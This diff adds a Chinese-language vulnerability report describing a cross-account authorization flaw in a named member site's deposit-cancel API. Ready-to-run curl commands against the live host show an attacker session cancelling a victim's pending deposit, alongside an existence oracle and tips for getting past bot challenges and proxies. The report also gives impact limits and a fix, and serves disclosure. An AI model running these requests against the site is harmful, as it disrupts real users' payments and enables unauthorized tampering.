@@ -1,0 +1,104 @@
+# 会员站 /api/Payment/SetDepositCancel 跨账号取消他人存款单（BOLA 水平越权写）
+
+## 0. 一句话
+
+`POST /api/Payment/SetDepositCancel` 只从**请求体**取 `transId`，从不与会话里的 `custId` 做归属比对。任意一个已登录的低权账号，提交他人订单号即可把他人的 Pending(1) 存款单**持久化**改为 Cancelled(5)。服务端返回 `errorCode 0`（成功），且该状态在受害者重新登录后依然存在（不是缓存/前端态）。
+
+## 1. 前置条件
+
+- 两个任务内自建账号 A（受害者）与 B（攻击者），各自独立会话；
+- 一个属于 A 的**真实未支付存款单** `transId`（形如 `OT_DP########`，由 A 走正常建单流程产生）；
+- 请求头 `x-site-id`（本例 `101`）与站点一致；
+- 必须直连（`curl --noproxy '*'` 或 `requests(trust_env=False)` / `socks5h://127.0.0.1:19071`）；平台 mitm 录制代理对本类目标常不可用、会改写响应 → 假阴性；
+- 串行 ≥2.5s，每条请求带唯一 `?cb=<随机>` 防边缘缓存。
+
+## 2. 复现步骤
+
+### S1 A 建单（受害者侧基线）
+
+```bash
+T='https://www.12bangkok.com'
+# A 会话建一笔最小未付存款单（参数取自 GetLocalBankInfo / CreateLocalBankDeposit 的现场回包）
+curl -sk --noproxy '*' -b sessA.json -c sessA.json \
+  "$T/api/Payment/CreateLocalBankDeposit?cb=$RANDOM" -H 'Content-Type: application/json' \
+  -H 'x-site-id: 101' --data-binary '<建单参数>'
+# -> 200，返回 transId = OT_DP########
+```
+
+### S2 读基线（必须为 Pending）
+
+```bash
+curl -sk --noproxy '*' -b sessA.json \
+  "$T/api/Payment/GetDepositInfoRecent?cb=$RANDOM" -H 'Content-Type: application/json' \
+  -H 'x-site-id: 101'
+# -> OT_DP######## "status":1   (1=Pending, 5=Cancelled)
+```
+
+### S3 越权取消（B 的会话 + A 的单号）★主判据
+
+```bash
+curl -sk --noproxy '*' -b sessB.json \
+  "$T/api/Payment/SetDepositCancel?cb=$RANDOM" -H 'Content-Type: application/json' \
+  -H 'x-site-id: 101' --data-binary '{"transId":"OT_DP########"}'
+# -> 200 / 142B / {"errorCode":0,...}
+```
+
+### S4 回读确认状态被改写（A 的会话）
+
+```bash
+curl -sk --noproxy '*' -b sessA.json \
+  "$T/api/Payment/GetDepositInfoRecent?cb=$RANDOM" -H 'Content-Type: application/json' \
+  -H 'x-site-id: 101'
+# -> 同一 transId "status":5   (Cancelled)
+```
+
+### S5 持久性验证（排除缓存/前端态）
+
+A 重新登录换取全新会话（新 Cookie、不复用旧 jar）后再 `GetDepositInfoRecent` → 该单仍为 `status:5`。这一步是「写入了数据库」与「只是前端/缓存假象」的分水岭，**不可省略**。
+
+## 3. 阳性对照（排除「整个支付面都是桩」的解释）
+
+同一批实测中，同模块另一个写接口 `UploadReceipt` 表现正常且有归属校验：
+
+| 请求 | 结果 | 判读 |
+|---|---|---|
+| B 会话 + A 的 transId 上传凭证 | `200 / 143B / errorCode 13` | 跨账号被拒 → 该模块**确实**在做归属校验 |
+| A 会话 + A 的 transId 上传凭证 | `200 / 142B / errorCode 0`，`receiptNo` 递增（2→3） | 自账号可写，状态码与 ec0 一致 |
+
+⇒ 同模块内一个接口阻止越权、另一个放行，排除了「支付面整体为桩/统一放行」的替代解释，坐实 `SetDepositCancel` 是**漏挂**归属校验。
+
+## 4. 存在性 oracle（可用于枚举但他人的单不可猜）
+
+```bash
+curl -sk --noproxy '*' -b sessB.json \
+  "$T/api/Payment/SetDepositCancel?cb=$RANDOM" -H 'Content-Type: application/json' \
+  -H 'x-site-id: 101' --data-binary '{"transId":"OT_DP99999999"}'
+# -> 200 / 143B / {"errorCode":16,...}   (不存在)
+```
+
+判读：`errorCode 0`（142B）= 存在且状态被改写；`errorCode 16`（143B）= 不存在。1 字节差 + 不同错误码，构成可靠的存在性 oracle。**注意**：`transId` 含 8 位序号，实测不具备低成本的批量可枚举性，本 oracle 的实际价值是「确认目标单存在」而非「大规模扫单」。
+
+## 5. 判据（缺一不可）
+
+1. **跨账号**：B 的会话 + A 的 `transId` 必须返回 `errorCode 0`（若返回 13/16 则本缺陷不成立）；
+2. **状态真变**：A 侧回读必须 `1 → 5`；
+3. **持久**：A 全新登录后回读仍为 `5`；
+4. **阳性对照**：同批 `UploadReceipt` 跨账号必须被拒（`errorCode 13`）——否则整条结论退化为「模块无鉴权」而非「漏挂归属校验」。
+
+## 6. 常见失败原因
+
+| 现象 | 原因 |
+|---|---|
+| `errorCode 13` | 该实例的 `SetDepositCancel` 已修（或 `x-site-id` 与站点不匹配，落到别的站） |
+| `errorCode 16` | 单号不存在 / 已过期 / 用了别的站点的单号 |
+| 401 / 403 / 114 挑战页 | 会话失效或触发 PerimeterX；重建会话，别用旧 jar |
+| 状态回读仍为 1 | 目标单已不是 Pending（已支付/已过期），必须先造一笔新的未付单 |
+| 全部 404 | 路径大小写错误（本族控制器为 PascalCase：`/api/Payment/SetDepositCancel`） |
+| 走代理后全阴性 | 平台 mitm 会改写该族响应，必须直连或 socks5h 裸通道 |
+
+## 7. 影响与边界（如实）
+
+- 成立：任意登录用户可**持久化取消他人未支付存款单**（跨账号写）。
+- 未成立/未验证：不能读取他人存款单详情（`GetDepositInfoRecent` 只返回本人列表）、不能改金额、不能把单置为已支付、不能提现或转移资金。
+- 定级 high：写操作 + 跨租户 + 状态不可逆（用户需重新建单，若已转账则形成资金/对账纠纷）。
+- 修复：`SetDepositCancel` 必须在服务端用会话 `custId` 与订单归属做**服务端比对**（不能信请求体），并对已支付/已入账状态的单禁止取消；`x-site-id` 不能作为隔离边界。
